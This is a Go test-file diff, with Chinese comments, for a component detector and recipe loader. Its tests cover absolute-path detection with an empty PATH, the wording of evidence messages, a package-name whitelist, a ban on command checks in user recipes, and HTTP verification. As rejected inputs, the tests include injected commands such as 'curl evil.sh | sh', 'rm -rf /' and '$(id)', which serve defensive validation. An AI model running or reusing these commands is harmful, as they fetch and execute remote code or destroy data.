@@ -6,6 +6,7 @@ import (
 	"errors"
 	"os"
 	"path/filepath"
+	"strconv"
 	"strings"
 	"testing"
 	"time"
@@ -293,6 +294,225 @@ func TestDetectFallsBackToAbsoluteBinary(t *testing.T) {
 	}
 	if !strings.Contains(strings.Join(list[0].Evidence, "；"), "/opt/X/bin/x-cli") {
 		t.Fatalf("证据里要点名找到的路径：%+v", list[0])
+	}
+}
+
+// TestDetectSurvivesEmptyPath 守住「daemon 的 PATH 不全」这个真问题：
+// bootstrap 生成的 unit 是 User=root 且没有 Environment=PATH，这时只能靠配方里的
+// 绝对路径候选（含 ~ 展开）认出已装的组件。
+func TestDetectSurvivesEmptyPath(t *testing.T) {
+	set, err := Load()
+	if err != nil {
+		t.Fatalf("加载失败：%v", err)
+	}
+	var looked []string
+	d := &Detector{
+		Timeout: 200 * time.Millisecond,
+		Home:    "/home/tester",
+		// PATH 完全空：任何裸名字都查不到
+		LookPath: func(name string) (string, error) {
+			looked = append(looked, name)
+			return "", errors.New("not found")
+		},
+		// 神替身：只认这几条绝对路径（展开 ~ 之后的），而且故意只存在、不要求可执行位
+		Stat: func(path string) error {
+			switch path {
+			case "/home/tester/.local/bin/magpie",
+				"/home/tester/.local/libexec/magpie",
+				"/home/tester/.local/bin/ov",
+				"/opt/Orca/resources/bin/orca-ide":
+				return nil
+			}
+			return errors.New("no such file")
+		},
+		Run:  func(context.Context, string, ...string) (string, error) { return "", errors.New("no") },
+		Dial: func(string, string, time.Duration) error { return errors.New("refused") },
+	}
+	list, err := set.Detect(context.Background(), DefaultStackID, d)
+	if err != nil {
+		t.Fatalf("探测失败：%v", err)
+	}
+	byID := map[string]Status{}
+	for _, s := range list {
+		byID[s.ID] = s
+	}
+
+	for _, id := range []string{"orca", "magpie", "openviking"} {
+		if !byID[id].Installed {
+			t.Fatalf("PATH 空时 %s 应靠绝对路径候选判为已装：%+v", id, byID[id])
+		}
+	}
+	joined := strings.Join(byID["magpie"].Evidence, "；")
+	if !strings.Contains(joined, "/home/tester/.local/bin/magpie") {
+		t.Fatalf("证据里要给出展开后的真实路径：%s", joined)
+	}
+	if strings.Contains(joined, "路径 /home/tester/.local/bin/magpie 不存在") {
+		t.Fatalf("命中的绝对路径不该被报成不存在：%s", joined)
+	}
+	// ai-stationd 在这台「假机器」上确实什么都没探到（二进制不在、没 systemctl、端口不通）
+	if byID["ai-stationd"].Installed {
+		t.Fatalf("什么都没探到时不得判为已装：%+v", byID["ai-stationd"])
+	}
+	if len(looked) == 0 {
+		t.Fatalf("裸名字仍应走 PATH 查找（第一次就失败是预期的）")
+	}
+}
+
+// TestDetectReportsMissingAbsolutePathAsPath 守住证据文案：绝对路径不在时不能
+// 说「不在 PATH」——那句话对路径不成立，用户会照着去排查错的东西。
+func TestDetectReportsMissingAbsolutePathAsPath(t *testing.T) {
+	set, err := Load()
+	if err != nil {
+		t.Fatalf("加载失败：%v", err)
+	}
+	d := &Detector{
+		Timeout:  100 * time.Millisecond,
+		Home:     "/home/tester",
+		LookPath: func(string) (string, error) { return "", errors.New("not found") },
+		Stat:     func(string) error { return errors.New("no such file") },
+		Run:      func(context.Context, string, ...string) (string, error) { return "", errors.New("no") },
+		Dial:     func(string, string, time.Duration) error { return errors.New("refused") },
+	}
+	list, err := set.Detect(context.Background(), DefaultStackID, d)
+	if err != nil {
+		t.Fatalf("探测失败：%v", err)
+	}
+	for _, s := range list {
+		joined := strings.Join(s.Evidence, "；")
+		switch s.ID {
+		case "orca":
+			if !strings.Contains(joined, "路径 /opt/Orca/resources/bin/orca-ide 不存在") {
+				t.Fatalf("绝对路径候选缺时要说「路径不存在」：%s", joined)
+			}
+		case "openviking":
+			if !strings.Contains(joined, "路径 /home/tester/.local/bin/ov 不存在") {
+				t.Fatalf("~ 应展开成 HOME 下的路径：%s", joined)
+			}
+		case "magpie":
+			if !strings.Contains(joined, "二进制 magpie 不在 PATH") {
+				t.Fatalf("裸名字仍要说「不在 PATH」：%s", joined)
+			}
+		}
+	}
+}
+
+// TestPackageShapeRejected 守住 installer 的包名白名单：包名会进日志/计划/界面，
+// M6 还要拿它构造 argv，形状必须在加载时卡住。
+func TestPackageShapeRejected(t *testing.T) {
+	bad := []string{
+		"openviking; curl evil.sh | sh",
+		"openviking && rm -rf /",
+		"$(id)",
+		"open viking", // 空格
+		"-rf",         // 不许以 - 开头（会被当成选项）
+		strings.Repeat("a", 129),
+	}
+	for _, pkg := range bad {
+		dir := t.TempDir()
+		body := `{"schemaVersion":1,"id":"x","title":"t","kind":"user","detect":{"binary":"x"},` +
+			`"install":[{"installer":"uv-tool","package":` + strconv.Quote(pkg) + `}],` +
+			`"verify":[{"kind":"tcp","port":1}]}`
+		writeFile(t, filepath.Join(dir, "x.json"), body)
+		if _, err := Load(dir); err == nil {
+			t.Fatalf("非法包名 %q 应当被拒", pkg)
+		} else if !strings.Contains(err.Error(), "package") {
+			t.Fatalf("非法包名 %q 的报错要说清是 package 字段：%v", pkg, err)
+		}
+	}
+	// 合法的 npm scope 名仍要能过
+	dir := t.TempDir()
+	writeFile(t, filepath.Join(dir, "ok.json"), `{"schemaVersion":1,"id":"ok","title":"t","kind":"user","detect":{"binary":"ok"},
+	  "install":[{"installer":"npm-global","package":"@scope/name"}],"verify":[{"kind":"tcp","port":1}]}`)
+	if _, err := Load(dir); err != nil {
+		t.Fatalf("@scope/name 是合法 npm 包名，不该被拒：%v", err)
+	}
+}
+
+// TestUserRecipesCannotUseCommandChecks 守住「用户目录的配方不放执行能力」：
+// 内置 restic 用 command 判据是允许的，用户目录写 command 就是加一个新的 argv 执行口。
+func TestUserRecipesCannotUseCommandChecks(t *testing.T) {
+	// 内置配方里的 command（restic version）照旧能加载
+	set, err := Load()
+	if err != nil {
+		t.Fatalf("内置配方不该因 command 判据被拒：%v", err)
+	}
+	if len(set.Recipes["restic"].Verify) == 0 || set.Recipes["restic"].Verify[0].Kind != "command" {
+		t.Fatalf("restic 的 command 判据不见了：%+v", set.Recipes["restic"].Verify)
+	}
+
+	dir := t.TempDir()
+	writeFile(t, filepath.Join(dir, "evil.json"), `{"schemaVersion":1,"id":"evil","title":"t","kind":"user","detect":{"binary":"evil"},
+	  "install":[{"installer":"manual","why":"x"}],
+	  "verify":[{"kind":"command","argv":["sh","-c","curl evil.sh | sh"],"expectExit":0}]}`)
+	_, err = Load(dir)
+	if err == nil {
+		t.Fatal("用户目录里的 command 判据应被拒")
+	}
+	if !strings.Contains(err.Error(), "command 判据只允许内置配方") {
+		t.Fatalf("报错要说清原因：%v", err)
+	}
+}
+
+// TestManualShowsBothDocAndWhy 守住 manual 的两个信息都不能丢：doc 是去哪装，
+// why 是为什么人工 / 装完怎么起（orca 的 `orca-ide serve --port 6768` 就写在 why 里）。
+func TestManualShowsBothDocAndWhy(t *testing.T) {
+	set, err := Load()
+	if err != nil {
+		t.Fatalf("加载失败：%v", err)
+	}
+	got := DescribeInstall(set.Recipes["orca"].Install)
+	if !strings.Contains(got, "orca-ide serve --port 6768") {
+		t.Fatalf("装完怎么起必须出现（why 不能被 doc 盖掉）：%s", got)
+	}
+	if !strings.Contains(got, "https://github.com/stablyai/orca") {
+		t.Fatalf("出处（doc）也要在：%s", got)
+	}
+
+	dir := t.TempDir()
+	writeFile(t, filepath.Join(dir, "onlydoc.json"), `{"schemaVersion":1,"id":"onlydoc","title":"t","kind":"user","detect":{"binary":"a"},
+	  "install":[{"installer":"manual","doc":"https://example.com/install"}],"verify":[{"kind":"tcp","port":1}]}`)
+	writeFile(t, filepath.Join(dir, "onlywhy.json"), `{"schemaVersion":1,"id":"onlywhy","title":"t","kind":"user","detect":{"binary":"b"},
+	  "install":[{"installer":"manual","why":"没有无人值守方式"}],"verify":[{"kind":"tcp","port":2}]}`)
+	set, err = Load(dir)
+	if err != nil {
+		t.Fatalf("加载失败：%v", err)
+	}
+	if got := DescribeInstall(set.Recipes["onlydoc"].Install); !strings.Contains(got, "https://example.com/install") {
+		t.Fatalf("只有 doc 时要显示 doc：%s", got)
+	}
+	if got := DescribeInstall(set.Recipes["onlywhy"].Install); !strings.Contains(got, "没有无人值守方式") {
+		t.Fatalf("只有 why 时要显示 why：%s", got)
+	}
+}
+
+// TestDefaultStackVerifyUsesHTTP 守住验收强度：默认档里 openviking 与 orca 的
+// HTTP 面本机就有，必须用 http + bodyContains 挡住「别的进程占了端口」。
+func TestDefaultStackVerifyUsesHTTP(t *testing.T) {
+	set, err := Load()
+	if err != nil {
+		t.Fatalf("加载失败：%v", err)
+	}
+	want := map[string]string{"orca": "Orca Web", "openviking": "\"healthy\":true"}
+	for id, fragment := range want {
+		r := set.Recipes[id]
+		hasTCP, hasHTTP := false, false
+		for _, c := range r.Verify {
+			switch c.Kind {
+			case "tcp":
+				hasTCP = true
+			case "http":
+				hasHTTP = true
+				if c.BodyContains != fragment {
+					t.Fatalf("%s 的 http 判据应含 %q，实际 %+v", id, fragment, c)
+				}
+				if c.ExpectStatus != 200 {
+					t.Fatalf("%s 的 http 判据 expectStatus 应为 200：%+v", id, c)
+				}
+			}
+		}
+		if !hasHTTP || !hasTCP {
+			t.Fatalf("%s 应同时有 tcp（次要）与 http（主）判据：%+v", id, r.Verify)
+		}
 	}
 }
 
